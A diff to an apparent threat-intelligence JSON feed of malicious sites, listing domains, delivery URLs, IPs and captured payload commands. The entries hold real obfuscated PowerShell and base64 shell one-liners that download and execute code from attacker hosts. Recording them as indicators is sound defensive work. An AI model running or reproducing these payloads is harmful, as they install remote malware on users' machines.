@@ -1,5 +1,62 @@
 [
   {
+    "UrlDomain": "waterdamagerestorationalpineca.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/2931a7d23031eebc"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [],
+    "Payload": "irm 'browser.older-codes.beer/2931a7d23031eebc'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/2931a7d23031eebc"
+    ],
+    "ReportId": "cmxqmrksu02o80oml3q2dadhj",
+    "ScannedAt": "2026-12-16T21:16:25.797000+00:00"
+  },
+  {
+    "UrlDomain": "fillform-mit.com",
+    "DeliveryUrl": [
+      "ysetbot.com"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "104.21.29.192"
+    ],
+    "Related": [
+      {
+        "Value": "t.co",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "powershell \"$Zy=New-Module -AsCustomObject -ScriptBlock {function _jyiu{if($true){&('Invoke-#Expression'-replace'^([^\\#]*)\\#(.*)$','$1$2') $($bOs='Invo'+'ke-'+'RestMethod'; &$bOs ('ysetbo'+'t[.]co'+'m/i'))}}};$Zy._jyiu()\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxqmr07502nn0omlo2a1gdp7",
+    "ScannedAt": "2026-12-16T21:15:59.052000+00:00"
+  },
+  {
+    "UrlDomain": "nextstephr.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "103.53.43.226"
+    ],
+    "Related": [
+      {
+        "Value": "kfiedjf.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "powershell \"function lhe { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = lhe(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/kfiedjf[.]com/BOUG` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); lhe $d.Content\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxqmqpjl02n80omlg4rj04h0",
+    "ScannedAt": "2026-12-16T21:15:45.239000+00:00"
+  },
+  {
     "UrlDomain": "kcherbs.com",
     "DeliveryUrl": [
       "sky.dolcefantasia.us"
@@ -14292,25 +14349,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxf90b10013j0omlno603ha6",
     "ScannedAt": "2026-12-08T22:05:50.476000+00:00"
-  },
-  {
-    "UrlDomain": "eleglance.org",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "66.235.200.146"
-    ],
-    "Related": [
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29946086",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "_e6bb=f37ffc;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC80NGYzNTNhNzc3ZmU1YWM0OTUxODk0ZDI1ZDFkNjE3OTEyNDEwYmY0ODQxYjJhMDIwMGMyNGEzYmI4NmQ3ZjExJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxf7ouvm01100omlvns0v56w",
-    "ScannedAt": "2026-12-08T21:28:56.476000+00:00"
   }
 ]
